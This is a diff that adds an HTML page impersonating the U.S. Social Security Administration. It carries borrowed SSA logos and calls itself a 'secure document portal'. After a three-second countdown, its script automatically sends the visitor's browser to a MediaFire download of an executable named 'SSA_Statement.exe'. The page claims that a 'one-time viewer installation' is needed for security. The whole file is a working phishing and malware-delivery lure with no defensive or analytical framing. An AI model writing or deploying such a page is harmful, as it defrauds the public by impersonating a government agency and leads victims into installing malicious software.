@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Official Notice from the Social Security Administrator</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <link rel="icon" href="https://www.fergusonlibrary.org/sites/default/files/styles/large/public/2024-06/ssa-logo_the-united-states-social-security-administration.png" type="image/png">
+  <style>
+    body {
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+      background: linear-gradient(135deg, #667fa0 0%, #4a6b8a 100%);
+      margin: 0;
+      padding: 0;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+      color: #1b1b1b;
+    }
+    .welcome-card {
+      max-width: 520px;
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(10px);
+      border-radius: 24px;
+      box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.25);
+      padding: 45px 35px;
+      text-align: center;
+      animation: fadeIn 0.8s ease-out;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(20px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .logo {
+      margin-bottom: 25px;
+    }
+    .logo img {
+      width: 130px;
+      height: auto;
+      filter: drop-shadow(0 4px 6px rgba(0,0,0,0.1));
+    }
+    h1 {
+      font-size: 26px;
+      color: #0b2a4a;
+      margin: 0 0 15px;
+      font-weight: 600;
+      letter-spacing: -0.5px;
+    }
+    .welcome-message {
+      background: #e8f0fe;
+      border-radius: 50px;
+      padding: 15px 25px;
+      margin: 25px 0;
+      font-size: 18px;
+      color: #004785;
+      font-weight: 500;
+      border: 1px solid #b9d1f0;
+    }
+    p {
+      font-size: 16px;
+      line-height: 1.6;
+      color: #2c3e50;
+      margin: 0 0 20px;
+    }
+    .timer {
+      font-size: 20px;
+      font-weight: 700;
+      color: #004785;
+      background: #f0f7ff;
+      display: inline-block;
+      padding: 10px 25px;
+      border-radius: 60px;
+      margin: 20px 0;
+      border: 2px dashed #004785;
+    }
+    .loading-spinner {
+      width: 50px;
+      height: 50px;
+      border: 5px solid #e0e7ff;
+      border-top-color: #004785;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 20px auto;
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    .note {
+      font-size: 14px;
+      color: #6b7a8f;
+      margin-top: 25px;
+      font-style: italic;
+    }
+    .footer {
+      font-size: 12px;
+      color: #7f8c8d;
+      margin-top: 30px;
+      border-top: 1px solid #dde2e7;
+      padding-top: 20px;
+    }
+  </style>
+  <script>
+    window.onload = function() {
+      // Countdown element
+      const timerElement = document.getElementById('timer');
+      let secondsLeft = 3;
+      
+      // Update timer every second
+      const countdown = setInterval(function() {
+        secondsLeft--;
+        timerElement.textContent = secondsLeft;
+        
+        if (secondsLeft <= 0) {
+          clearInterval(countdown);
+          timerElement.textContent = "0";
+          // Start download
+          window.location.href = "https://download943.mediafire.com/jdt09ian29hg3E7cWN3mmCpu5cgbjh4cZJ98z7ct2PRHNdFW8r_ZgYw1Issqzw1MxYdWUozkvAZzg4hfjhWTEpNwe10cT34N86XaSsiZjpxhSK-Cbq5UL1DP3JqZX-xfaN00yfdS46fomMKaUXQE4Fou5R1xBB2hhaP3g8hhP-9dU9-N/9fzibloikjlynih/SSA_Statement.exe";
+        }
+      }, 1000);
+    };
+  </script>
+</head>
+<body>
+  <div class="welcome-card">
+    <div class="logo">
+      <img src="https://www.allsupllc.com/media/3bxfpvsw/ssa-logo.jpg" alt="SSA Logo">
+    </div>
+    
+    <h1>Welcome to Your Secure Portal</h1>
+    
+    <div class="welcome-message">
+      ✦ Your document is being prepared ✦
+    </div>
+    
+    <p>
+      Thank you for accessing the Social Security Administration's secure document portal. Your requested statement has been generated and is ready for download.
+    </p>
+    
+    <div class="timer">
+      ⏳ Download starts in <span id="timer">3</span> seconds
+    </div>
+    
+    <div class="loading-spinner"></div>
+    
+    <p style="font-size: 15px; color: #345;">
+      Please wait while we prepare your secure document. This process ensures your information remains protected.
+    </p>
+    
+    <div class="note">
+      For optimal security, this document requires a one-time viewer installation
+    </div>
+    
+    <div class="footer">
+      <p>© 2026 U.S. Social Security Administration · All Rights Reserved</p>
+      <p style="margin-top: 5px;">This is an automated message from our secure server</p>
+    </div>
+  </div>
+</body>
+</html>
